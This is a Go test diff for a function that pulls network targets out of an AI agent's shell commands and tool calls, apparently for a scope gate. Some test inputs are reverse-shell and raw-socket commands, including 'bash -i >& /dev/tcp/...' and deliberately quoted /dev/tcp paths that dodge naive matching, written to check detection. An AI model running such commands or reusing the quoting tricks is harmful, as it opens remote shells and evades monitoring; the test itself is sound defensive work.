@@ -173,6 +173,155 @@ func TestExtractTargets(t *testing.T) {
 	}
 }
 
+func TestExtractTargetsVersionTokensAndBoundaries(t *testing.T) {
+	app := Target{TargetDomain, "app.example.com", 443}
+	cases := []struct {
+		name string
+		cmd  string
+		want []Target
+	}{
+		{
+			name: "chrome user-agent in curl",
+			cmd:  `curl -s -H "User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/156.0.0.0 Safari/537.36" https://app.example.com/`,
+			want: []Target{app},
+		},
+		{
+			name: "other browser and client UA version tokens",
+			cmd:  `curl -A "Mozilla/5.0 Chrome/156.0.0.0 CriOS/156.0.0.0 Edg/156.0.0.0 EdgA/156.0.0.0 OPR/112.0.0.0 Version/1.2.3.4 Go-http-client/1.2.3.4" https://app.example.com/`,
+			want: []Target{app},
+		},
+		{
+			name: "version token with a port or prefix suffix stays a target",
+			cmd:  `curl 156.0.0.0:443 10.0.0.0/24`,
+			want: []Target{{TargetIP, "156.0.0.0", 443}, {TargetCIDR, "10.0.0.0/24", 0}},
+		},
+		{
+			name: "UA version with a port is requested, not dropped",
+			cmd:  `curl -H "User-Agent: Chrome/156.0.0.0:443" https://app.example.com/`,
+			want: []Target{app, {TargetIP, "156.0.0.0", 443}},
+		},
+		{
+			name: "shell parameter default expansion stays a target",
+			cmd:  `curl ${x-192.0.2.10}`,
+			want: []Target{{TargetIP, "192.0.2.10", 0}},
+		},
+		{
+			name: "indirect parameter default expansion stays a target",
+			cmd:  `x=y; curl ${!x-192.0.2.10}`,
+			want: []Target{{TargetIP, "192.0.2.10", 0}},
+		},
+		{
+			name: "shell parameter default in an authority stays a target",
+			cmd:  `curl http://${x-192.0.2.10}:8080/admin`,
+			want: []Target{{TargetIP, "192.0.2.10", 0}},
+		},
+		{
+			name: "shell parameter default CIDR stays a target",
+			cmd:  `nmap ${x-10.0.0.0/24}`,
+			want: []Target{{TargetCIDR, "10.0.0.0/24", 0}},
+		},
+		{
+			name: "quoted /dev/tcp path stays a target",
+			cmd:  `exec 3<>'/dev/'tcp/203.0.113.1/4444`,
+			want: []Target{{TargetIP, "203.0.113.1", 0}},
+		},
+		{
+			name: "doubly quoted /dev/tcp path stays a target",
+			cmd:  `exec 3<>/dev/''tcp/203.0.113.1/4444`,
+			want: []Target{{TargetIP, "203.0.113.1", 0}},
+		},
+		{
+			name: "quoted /dev/udp path stays a target",
+			cmd:  `exec 3<>/dev/""udp/10.0.0.1/53`,
+			want: []Target{{TargetIP, "10.0.0.1", 0}},
+		},
+		{
+			name: "protocol path with a port stays a target",
+			cmd:  `echo tcp/192.0.2.10:8080`,
+			want: []Target{{TargetIP, "192.0.2.10", 8080}},
+		},
+		{
+			name: "network prefix stays a target",
+			cmd:  `echo net/10.0.0.0/24`,
+			want: []Target{{TargetCIDR, "10.0.0.0/24", 0}},
+		},
+		{
+			name: "hyphen-delimited version token",
+			cmd:  `tar xf app-1.2.3.4 && echo chromium-156.0.0.0`,
+			want: nil,
+		},
+		{
+			name: "chrome UA with bare IPv4 target",
+			cmd:  `curl -H "User-Agent: Mozilla/5.0 Chrome/156.0.0.0 Safari/537.36" 192.0.2.10`,
+			want: []Target{{TargetIP, "192.0.2.10", 0}},
+		},
+		{
+			name: "chrome UA with same IPv4 as bare target",
+			cmd:  `curl -H "User-Agent: Chrome/156.0.0.0" 156.0.0.0`,
+			want: []Target{{TargetIP, "156.0.0.0", 0}},
+		},
+		{
+			name: "chrome UA with http URL IPv4 target",
+			cmd:  `curl -H "User-Agent: Chrome/156.0.0.0" http://156.0.0.1/`,
+			want: []Target{{TargetIP, "156.0.0.1", 80}},
+		},
+		{
+			name: "chrome UA with Host header IPv4 and loopback URL",
+			cmd:  `curl -H "User-Agent: Chrome/156.0.0.0" -H "Host: 192.168.1.1" http://127.0.0.1`,
+			want: []Target{{TargetIP, "127.0.0.1", 80}, {TargetIP, "192.168.1.1", 0}},
+		},
+		{
+			name: "chrome UA with IPv4:port target",
+			cmd:  `curl -H "User-Agent: Chrome/156.0.0.0" 156.0.0.1:8443`,
+			want: []Target{{TargetIP, "156.0.0.1", 8443}},
+		},
+		{
+			name: "chrome UA with CIDR target",
+			cmd:  `nmap -sV --script-args http.useragent=Chrome/156.0.0.0 10.0.0.0/24`,
+			want: []Target{{TargetCIDR, "10.0.0.0/24", 0}},
+		},
+		{
+			name: "bash /dev/tcp path stays a target",
+			cmd:  `bash -i >& /dev/tcp/203.0.113.1/4444 0>&1`,
+			want: []Target{{TargetIP, "203.0.113.1", 0}},
+		},
+		{
+			name: "bash /dev/udp path stays a target",
+			cmd:  `exec 3<>/dev/udp/10.0.0.1/53`,
+			want: []Target{{TargetIP, "10.0.0.1", 0}},
+		},
+		{
+			name: "numeric prefix before slash stays a target",
+			cmd:  `echo 2024/192.0.2.10`,
+			want: []Target{{TargetIP, "192.0.2.10", 0}},
+		},
+		{
+			name: "double slash before IPv4 stays a target",
+			cmd:  `curl //192.0.2.10/`,
+			want: []Target{{TargetIP, "192.0.2.10", 0}},
+		},
+		{
+			name: "hyphenated IPv4 range keeps both endpoints",
+			cmd:  `nmap 192.0.2.1-192.0.2.10`,
+			want: []Target{{TargetIP, "192.0.2.1", 0}, {TargetIP, "192.0.2.10", 0}},
+		},
+	}
+	for _, c := range cases {
+		t.Run(c.name, func(t *testing.T) {
+			wantTargets(t, "Bash", targetsOf("Bash", command(c.cmd)), c.want...)
+			wantTargets(t, "shell_open", targetsOf("shell_open", command(c.cmd)), c.want...)
+			wantTargets(t, "Monitor", targetsOf("Monitor", command(c.cmd)), c.want...)
+			wantTargets(t, "shell_send", targetsOf("shell_send", map[string]string{"text": c.cmd + "\n"}), c.want...)
+		})
+	}
+
+	// Unknown tools also scan string leaves with the same rule.
+	wantTargets(t, "unknown tool UA header", targetsOf("mcp__http__request", map[string]any{
+		"url":     "https://app.example.com/",
+		"headers": map[string]string{"User-Agent": "Mozilla/5.0 Chrome/156.0.0.0 Safari/537.36"},
+	}), app)
+}
+
 // Every MCP tool and every deferred custom tool is called through
 // ExecuteExtraTool: the gate reads the inner tool name and its parameters.
 func TestExtractUnwrapsExecuteExtraTool(t *testing.T) {
